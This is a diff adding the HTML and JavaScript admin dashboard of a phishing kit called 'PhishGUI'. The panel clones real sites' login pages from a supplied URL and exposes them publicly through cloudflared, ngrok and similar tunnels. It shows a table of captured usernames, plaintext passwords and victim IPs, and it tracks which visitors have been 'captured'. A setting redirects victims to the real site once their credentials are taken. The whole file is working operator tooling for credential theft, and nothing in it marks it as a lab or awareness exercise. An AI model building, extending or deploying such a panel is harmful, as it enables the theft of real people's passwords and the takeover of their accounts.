@@ -1,0 +1,327 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PhishGUI — live</title>
+<style>
+  :root { color-scheme: dark; --bg:#080d16; --panel:#0f1727; --line:#1d2941; --txt:#e6edfa; --dim:#7d8ea9; --acc:#22c55e; }
+  * { box-sizing: border-box; }
+  body { margin:0; background:var(--bg); color:var(--txt); font:14px/1.5 -apple-system,Segoe UI,Roboto,sans-serif; padding-bottom:60px; }
+  header { display:flex; flex-wrap:wrap; gap:12px; align-items:center; justify-content:space-between;
+           padding:14px 18px; border-bottom:1px solid var(--line); background:#0b1220; position:sticky; top:0; z-index:9; }
+  header h1 { font-size:15px; margin:0; letter-spacing:.06em; text-transform:uppercase; color:var(--acc); }
+  .row { display:flex; gap:8px; align-items:center; flex-wrap:wrap; }
+  button, .btn { padding:7px 12px; border-radius:7px; border:1px solid var(--line); background:#16213a;
+                 color:var(--txt); font-size:12.5px; font-weight:550; cursor:pointer; text-decoration:none; }
+  button:hover, .btn:hover { border-color:#2f4570; }
+  .danger { color:#fca5a5; }
+  .main { padding:18px; max-width:1400px; margin:0 auto; }
+  .stats { display:grid; grid-template-columns:repeat(auto-fit,minmax(140px,1fr)); gap:10px; margin-bottom:18px; }
+  .stat { background:var(--panel); border:1px solid var(--line); border-radius:11px; padding:13px 15px; }
+  .stat b { display:block; font-size:24px; font-weight:700; }
+  .stat span { font-size:11px; text-transform:uppercase; letter-spacing:.1em; color:var(--dim); }
+  .stat.live b { color:var(--acc); }
+  h2 { font-size:12px; text-transform:uppercase; letter-spacing:.13em; color:var(--dim); margin:26px 0 10px; }
+  .grid { display:grid; gap:10px; grid-template-columns:repeat(auto-fill,minmax(255px,1fr)); }
+  .site { background:var(--panel); border:1px solid var(--line); border-radius:11px; padding:12px; }
+  .site.off { opacity:.45; }
+  .site .top { display:flex; gap:9px; align-items:center; margin-bottom:9px; }
+  .site img { width:19px; height:19px; border-radius:5px; }
+  .site .nm { font-weight:600; font-size:13.5px; flex:1; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+  .badge { font-size:11px; padding:2px 7px; border-radius:20px; background:#1a2740; color:var(--dim); }
+  .badge.on { background:#0d2b1a; color:#4ade80; }
+  .meta { display:flex; gap:10px; font-size:11.5px; color:var(--dim); margin-bottom:9px; }
+  .meta b { color:var(--txt); }
+  .acts { display:flex; gap:6px; flex-wrap:wrap; }
+  table { width:100%; border-collapse:collapse; background:var(--panel); border:1px solid var(--line);
+          border-radius:11px; overflow:hidden; font-size:12.5px; }
+  th, td { text-align:left; padding:8px 10px; border-bottom:1px solid var(--line); }
+  th { font-size:10.5px; text-transform:uppercase; letter-spacing:.1em; color:var(--dim); background:#0d1524; }
+  tr:last-child td { border-bottom:0; }
+  td.mono { font-family:ui-monospace,Menlo,monospace; font-size:12px; }
+  .pw { color:#fcd34d; }
+  .empty { padding:14px; color:var(--dim); font-size:12.5px; }
+  input[type=text], input[type=url], input[type=password], select {
+    padding:8px 10px; border-radius:7px; border:1px solid var(--line); background:#0a1120;
+    color:var(--txt); font-size:12.5px; }
+  .panelbox { background:var(--panel); border:1px solid var(--line); border-radius:11px; padding:14px; }
+  .panelbox .row { margin-bottom:10px; }
+  .panelbox label { font-size:11px; color:var(--dim); min-width:118px; display:inline-block; }
+  .urlbox { font-family:ui-monospace,monospace; font-size:11.5px; color:#93c5fd;
+            background:#0a1120; border:1px solid var(--line); padding:6px 9px; border-radius:7px; max-width:100%; overflow:auto; }
+  .hint { font-size:11.5px; color:var(--dim); }
+  .toast { position:fixed; bottom:16px; left:50%; transform:translateX(-50%); background:#166534;
+           color:#fff; padding:9px 16px; border-radius:9px; font-size:13px; opacity:0; transition:.25s; pointer-events:none; z-index:99; }
+  .toast.show { opacity:1; }
+  #qr { display:none; position:fixed; inset:0; background:rgba(3,7,14,.85); place-items:center; z-index:50; }
+  #qr.show { display:grid; }
+  #qr img { background:#fff; padding:12px; border-radius:12px; }
+</style>
+</head>
+<body>
+<header>
+  <h1>PhishGUI</h1>
+  <div class="row">
+    <span class="urlbox" id="puburl">local only</span>
+    <button onclick="copyUrl()">copy</button>
+    <button onclick="showQr()">QR</button>
+    <select id="tunnel">
+      <option value="none">no tunnel</option>
+      <option value="cloudflared">cloudflared</option>
+      <option value="ngrok">ngrok</option>
+      <option value="localhost.run">localhost.run</option>
+      <option value="serveo">serveo</option>
+    </select>
+    <a class="btn" href="/admin/export.csv">export CSV</a>
+    <a class="btn danger" href="/admin/logout">logout</a>
+  </div>
+</header>
+
+<div class="main">
+  <div class="stats" id="stats"></div>
+
+  <h2>Hosting</h2>
+  <div class="panelbox">
+    <div class="row"><label>Bind address</label>
+      <select id="hMode">
+        <option value="lan">LAN — 0.0.0.0</option>
+        <option value="localhost">localhost only — 127.0.0.1</option>
+        <option value="custom">custom</option>
+      </select>
+      <input type="text" id="hCustom" placeholder="192.168.1.20" style="width:150px">
+      <input type="text" id="hPort" placeholder="8080" style="width:80px">
+      <button onclick="applyHost()">apply &amp; restart</button>
+      <button onclick="restartNow()">restart server</button>
+    </div>
+    <div class="row"><label>Local</label><span class="urlbox" id="localUrl">—</span></div>
+    <div class="row"><label>LAN</label><span class="urlbox" id="lanUrl">—</span></div>
+    <div class="row"><label>Uptime</label><span class="badge" id="uptime">—</span></div>
+    <div class="row"><label>Tunnel</label><span class="badge" id="tunState">stopped</span>
+      <button onclick="stopTunnel()">stop tunnel</button>
+      <span class="badge" id="binState"></span></div>
+    <div class="row"><label>ngrok authtoken</label>
+      <input type="password" id="ngToken" placeholder="paste token (ngrok only)" style="flex:1">
+      <button onclick="saveToken()">save</button></div>
+    <div class="row"><label>Autostart tunnel</label>
+      <input type="checkbox" id="autostart" onchange="saveAutostart()"></div>
+    <div class="hint">cloudflared / ngrok binary missing ho to tunnel start karte hi
+      auto-download ho jayega (aarch64 + x86_64). Tunnel crash pe auto-restart with backoff.</div>
+  </div>
+
+  <h2>Pages</h2>
+  <div class="row" style="margin-bottom:10px">
+    <button onclick="refreshAll()">refresh all live</button>
+  </div>
+  <div class="grid" id="sites"></div>
+
+  <h2>Captured credentials</h2>
+  <table><thead><tr><th>Site</th><th>Username</th><th>Password</th><th>IP</th><th>Time</th></tr></thead>
+  <tbody id="creds"></tbody></table>
+
+  <h2>Active visitors</h2>
+  <table><thead><tr><th>Site</th><th>IP</th><th>Page</th><th>Status</th><th>Last seen</th></tr></thead>
+  <tbody id="visits"></tbody></table>
+
+  <h2>Add custom site</h2>
+  <div class="panelbox">
+    <div class="row"><input type="text" id="nName" placeholder="Display name" style="flex:1"></div>
+    <div class="row"><input type="url" id="nUrl" placeholder="https://site.com/login" style="flex:1"></div>
+    <div class="row"><input type="text" id="nColor" placeholder="#2563eb" style="width:110px">
+      <button onclick="addSite()">add &amp; fetch</button></div>
+  </div>
+
+  <h2>Settings</h2>
+  <div class="panelbox">
+    <div class="row"><label>Redirect after capture</label>
+      <select id="sMode">
+        <option value="real">real site</option>
+        <option value="custom">custom URL</option>
+        <option value="none">stay on "signing in"</option>
+      </select></div>
+    <div class="row"><label>Custom URL</label><input type="url" id="sCustom" style="flex:1"></div>
+    <div class="row"><label>Active window (s)</label><input type="text" id="sWindow" style="width:90px"></div>
+    <div class="row"><label>New admin password</label><input type="password" id="sPass" placeholder="unchanged"></div>
+    <div class="row"><button onclick="saveSettings()">save settings</button></div>
+  </div>
+</div>
+
+<div id="qr" onclick="this.classList.remove('show')"><img id="qrimg" alt=""></div>
+<div class="toast" id="toast"></div>
+
+<script>
+let state = {};
+const $ = id => document.getElementById(id);
+
+function toast(msg) {
+  const t = $("toast"); t.textContent = msg; t.classList.add("show");
+  setTimeout(() => t.classList.remove("show"), 1900);
+}
+function esc(s) {
+  return (s ?? "").toString().replace(/[&<>"']/g, c =>
+    ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+}
+function ago(ts) {
+  const s = Math.max(0, Math.floor(Date.now() / 1000 - ts));
+  if (s < 60) return s + "s ago";
+  if (s < 3600) return Math.floor(s / 60) + "m ago";
+  if (s < 86400) return Math.floor(s / 3600) + "h ago";
+  return Math.floor(s / 86400) + "d ago";
+}
+async function post(url, body) {
+  const r = await fetch(url, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: body ? JSON.stringify(body) : null
+  });
+  return r.json().catch(() => ({}));
+}
+function base() {
+  return (state.public_url || state.hosting?.lan_url || state.host || location.origin).replace(/\/$/, "");
+}
+function copyUrl() { navigator.clipboard.writeText(base()).then(() => toast("copied: " + base())); }
+function showQr() {
+  $("qrimg").src = "https://api.qrserver.com/v1/create-qr-code/?size=240x240&data=" + encodeURIComponent(base());
+  $("qr").classList.add("show");
+}
+
+async function load() {
+  const r = await fetch("/admin/api/live");
+  if (!r.ok) return;
+  state = await r.json();
+  render();
+}
+
+function render() {
+  const t = state.totals || {};
+  $("stats").innerHTML = `
+    <div class="stat live"><b>${state.active_total || 0}</b><span>active now</span></div>
+    <div class="stat"><b>${t.creds || 0}</b><span>passwords captured</span></div>
+    <div class="stat"><b>${t.sites || 0}</b><span>pages enabled</span></div>
+    <div class="stat"><b>${t.views || 0}</b><span>page views</span></div>
+    <div class="stat"><b>${t.ips || 0}</b><span>unique IPs</span></div>`;
+
+  $("puburl").textContent = state.public_url || (base() + "  (local)");
+
+  const h = state.hosting || {};
+  $("localUrl").textContent = h.local_url || "—";
+  $("lanUrl").textContent = h.lan_url || "—";
+  $("hMode").value = h.bind_mode || "lan";
+  $("hCustom").value = h.bind_custom || "";
+  $("hPort").value = h.port || "";
+  $("uptime").textContent = (h.uptime || 0) + "s";
+  $("autostart").checked = !!h.autostart;
+  const ts = h.tunnel || {};
+  $("tunState").textContent = (ts.state || "stopped") +
+    (ts.kind && ts.kind !== "none" ? " · " + ts.kind : "") +
+    (ts.restarts ? " · " + ts.restarts + " restarts" : "");
+  $("tunState").className = "badge" + (ts.state === "running" ? " on" : "");
+  $("binState").textContent = "cf:" + ((h.binaries && h.binaries.cloudflared) ? "ok" : "no") +
+    " ng:" + ((h.binaries && h.binaries.ngrok) ? "ok" : "no");
+  $("tunnel").value = (ts.kind && ts.kind !== "none") ? ts.kind : "none";
+
+  $("sites").innerHTML = state.sites.map(s => {
+    const fresh = s.snapshot_age === null ? "no snapshot"
+      : (s.snapshot_age < 3600 ? "fresh" : ago(Date.now() / 1000 - s.snapshot_age));
+    return `<div class="site ${s.enabled ? "" : "off"}">
+      <div class="top">
+        <img src="https://www.google.com/s2/favicons?domain=${esc(s.slug)}&sz=64" alt="">
+        <div class="nm">${esc(s.name)}</div>
+        <span class="badge ${s.active ? "on" : ""}">${s.active ? s.active + " live" : "idle"}</span>
+      </div>
+      <div class="meta"><span>hits <b>${s.hits}</b></span><span>views <b>${s.views}</b></span><span>${fresh}</span></div>
+      <div class="acts">
+        <a class="btn" href="/${esc(s.slug)}" target="_blank" rel="noopener">open</a>
+        <button onclick="copyOne('${esc(s.slug)}')">link</button>
+        <button onclick="refreshOne(${s.id})">fetch</button>
+        <button onclick="toggleOne(${s.id})">${s.enabled ? "disable" : "enable"}</button>
+        <button class="danger" onclick="delOne(${s.id}, '${esc(s.slug)}')">del</button>
+      </div>
+    </div>`;
+  }).join("") || `<div class="empty">no pages</div>`;
+
+  $("creds").innerHTML = state.creds.map(c => `<tr>
+    <td>${esc(c.name)}</td>
+    <td class="mono">${esc(c.username) || "—"}</td>
+    <td class="mono pw">${esc(c.password) || "—"}</td>
+    <td class="mono">${esc(c.ip)}</td>
+    <td>${ago(c.created)}</td></tr>`).join("") ||
+    `<tr><td colspan="5" class="empty">nothing captured yet</td></tr>`;
+
+  $("visits").innerHTML = state.visits.map(v => `<tr>
+    <td>${esc(v.name)}</td><td class="mono">${esc(v.ip)}</td>
+    <td class="mono">${esc(v.page)}</td>
+    <td>${v.status === "captured" ? '<span class="badge on">captured</span>' : '<span class="badge">browsing</span>'}</td>
+    <td>${ago(v.last_seen)}</td></tr>`).join("") ||
+    `<tr><td colspan="5" class="empty">no visitors</td></tr>`;
+}
+
+function copyOne(slug) { navigator.clipboard.writeText(base() + "/" + slug).then(() => toast("copied")); }
+async function toggleOne(id) { await post(`/admin/api/site/${id}/toggle`); load(); }
+async function refreshOne(id) {
+  toast("fetching live page…");
+  const r = await post(`/admin/api/site/${id}/refresh`);
+  toast(r.ok ? "snapshot updated" : "fetch failed: " + (r.error || "error"));
+  load();
+}
+async function refreshAll() { await post("/admin/api/refresh-all"); toast("refreshing all in background"); }
+async function delOne(id, slug) {
+  if (!confirm("Delete " + slug + " and its captured data?")) return;
+  await post(`/admin/api/site/${id}/delete`); load();
+}
+async function addSite() {
+  const name = $("nName").value.trim(), url = $("nUrl").value.trim();
+  if (!url) return toast("URL required");
+  const r = await post("/admin/api/site/add", { name, url, color: $("nColor").value || "#2563eb" });
+  if (!r.ok) return toast(r.error || "failed");
+  $("nName").value = $("nUrl").value = "";
+  toast("added, fetching…");
+  const list = await (await fetch("/admin/api/live")).json();
+  const created = (list.sites || []).find(s => s.slug === r.slug);
+  if (created) await refreshOne(created.id);
+  load();
+}
+async function saveSettings() {
+  await post("/admin/api/settings", {
+    redirect_mode: $("sMode").value,
+    custom_redirect: $("sCustom").value,
+    active_window: parseInt($("sWindow").value || "60", 10),
+    admin_pass: $("sPass").value
+  });
+  $("sPass").value = "";
+  toast("settings saved");
+}
+async function applyHost() {
+  const r = await post("/admin/api/host", {
+    mode: $("hMode").value, custom: $("hCustom").value,
+    port: parseInt($("hPort").value || "8080", 10)
+  });
+  if (!r.ok) return toast(r.error || "failed");
+  toast("restarting on new bind…");
+  setTimeout(() => location.reload(), 2600);
+}
+async function restartNow() { await post("/admin/api/restart"); toast("restarting…"); setTimeout(() => location.reload(), 2600); }
+async function stopTunnel() { await post("/admin/api/tunnel/stop"); toast("tunnel stopped"); load(); }
+async function saveToken() {
+  await post("/admin/api/tunnel", { kind: "none", token: $("ngToken").value });
+  $("ngToken").value = "";
+  toast("token saved"); load();
+}
+async function saveAutostart() { await post("/admin/api/settings", { autostart: $("autostart").checked }); toast("saved"); }
+
+$("tunnel").addEventListener("change", async e => {
+  const kind = e.target.value;
+  if (kind === "none") { await post("/admin/api/tunnel/stop"); toast("tunnel off"); return load(); }
+  toast("starting " + kind + "…");
+  const r = await post("/admin/api/tunnel", { kind });
+  toast(r.ok ? "public: " + r.url : "fail: " + (r.error || r.state));
+  load();
+});
+
+(async function boot() {
+  await load();
+  setInterval(load, 3000);
+})();
+</script>
+</body>
+</html>
